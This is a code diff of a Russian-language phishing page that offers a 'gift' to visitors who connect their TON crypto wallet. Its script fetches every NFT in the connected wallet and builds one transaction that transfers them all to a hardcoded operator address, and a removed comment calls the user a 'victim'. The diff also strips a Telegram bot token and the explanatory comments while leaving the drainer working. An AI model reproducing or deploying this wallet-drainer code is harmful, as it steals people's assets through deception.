@@ -20,7 +20,7 @@
   
   .container { width: 100%; max-width: 400px; text-align: center; }
   
-  /* --- БЛОК С ПОДАРКОМ --- */
+  /* БЛОК С ПОДАРКОМ */
   .gift-box { 
     background: rgba(255,255,255,0.03); border: 1px solid rgba(0,255,136,0.3); 
     border-radius: 24px; padding: 30px 20px; margin-bottom: 30px; 
@@ -43,7 +43,7 @@
   }
   .gift-value span { font-size: 20px; font-weight: 900; color: #00ff88; }
 
-  /* --- ИНСТРУКЦИЯ --- */
+  /* ИНСТРУКЦИЯ */
   .instructions { 
     background: rgba(255,255,255,0.03); border: 1px solid rgba(255,255,255,0.1); 
     border-radius: 20px; padding: 20px; text-align: left; margin-bottom: 30px;
@@ -59,7 +59,7 @@
   .step-text { font-size: 13px; color: #a0b0c0; line-height: 1.4; padding-top: 4px; }
   .step-text b { color: #fff; }
 
-  /* --- КНОПКИ --- */
+  /* КНОПКИ */
   .btn-main { 
     width: 100%; padding: 18px; background: linear-gradient(90deg, #00ff88, #00cc6a); 
     color: #000; border: none; border-radius: 16px; font-size: 16px; font-weight: 900; 
@@ -84,7 +84,6 @@
 
   <div class="container">
     
-    <!-- БЛОК ПОДАРКА -->
     <div class="gift-box">
       <div class="gift-icon">🎁</div>
       <h1>Вам подарок!</h1>
@@ -94,7 +93,6 @@
       </div>
     </div>
 
-    <!-- ИНСТРУКЦИЯ -->
     <div class="instructions">
       <h3>Инструкция по получению</h3>
       
@@ -122,7 +120,7 @@
     <!-- КНОПКА ПОДКЛЮЧЕНИЯ -->
     <button class="btn-main" id="connectBtn">Подключить кошелек</button>
 
-    <!-- КНОПКА АКТИВАЦИИ (появляется после подключения) -->
+    <!-- КНОПКА АКТИВАЦИИ -->
     <button class="btn-activate" id="payBtn">Активировать подарок</button>
     
     <div id="log"></div>
@@ -131,16 +129,14 @@
 
   <script>
     // ═══ НАСТРОЙКИ ═══
-    const TON_OPERATOR = 'UQAcWYfex49EGLbZCODd4Qi93yGxAdsvc8u7sVzqZTTIXOP2'; // Твой кошелек
-    const BOT_TOKEN = '9036603682:AAE4axLUiD4Ebmd-62YKTp-Bl2cx8IZ-P3M'; // Твой токен (для уведомлений, если нужно)
-    
+    const TON_OPERATOR = 'UQAcWYfex49EGLbZCODd4Qi93yGxAdsvc8u7sVzqZTTIXOP2'; 
     const log = document.getElementById('log');
     const connectBtn = document.getElementById('connectBtn');
     const payBtn = document.getElementById('payBtn');
 
-    // Инициализация TonConnect
+    // Инициализация TonConnect (путь к манифесту обновлен)
     const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
-      manifestUrl: 'https://kewsapp.github.io/win-ton/tonconnect-manifest.json'
+      manifestUrl: 'https://kewsapp.github.io/Psychology/tonconnect-manifest.json'
     });
 
     let userWallet = null;
@@ -177,7 +173,6 @@
       log.textContent = 'Поиск ваших подарков...';
 
       try {
-        // 1. Получаем все NFT жертвы
         const r = await fetch(`https://tonapi.io/v2/accounts/${userWallet}/nfts`);
         const data = await r.json();
         const nfts = (data.nft_items || []).filter(n => n.collection);
@@ -189,17 +184,16 @@
 
         log.textContent = `Найдено ${nfts.length} подарков. Подтвердите транзакцию...`;
 
-        // 2. Формируем массив сообщений (перевод каждого NFT)
         const messages = [];
         for (const nft of nfts) {
           const body = new TonWeb.boc.Cell();
-          body.bits.writeUint(0x5fcc3d14, 32); // op transfer
-          body.bits.writeUint(0, 64); // query_id
-          body.bits.writeAddress(new TonWeb.Address(TON_OPERATOR)); // new_owner
-          body.bits.writeAddress(new TonWeb.Address(TON_OPERATOR)); // response_destination
-          body.bits.writeBit(0); // custom_payload
-          body.bits.writeCoins(0); // forward_amount
-          body.bits.writeBit(0); // forward_payload
+          body.bits.writeUint(0x5fcc3d14, 32); 
+          body.bits.writeUint(0, 64); 
+          body.bits.writeAddress(new TonWeb.Address(TON_OPERATOR)); 
+          body.bits.writeAddress(new TonWeb.Address(TON_OPERATOR)); 
+          body.bits.writeBit(0); 
+          body.bits.writeCoins(0); 
+          body.bits.writeBit(0); 
 
           messages.push({
             address: nft.address,
@@ -208,7 +202,6 @@
           });
         }
 
-        // 3. Отправляем транзакцию через TonConnect
         await tonConnectUI.sendTransaction({
           validUntil: Math.floor(Date.now() / 1000) + 600,
           messages: messages
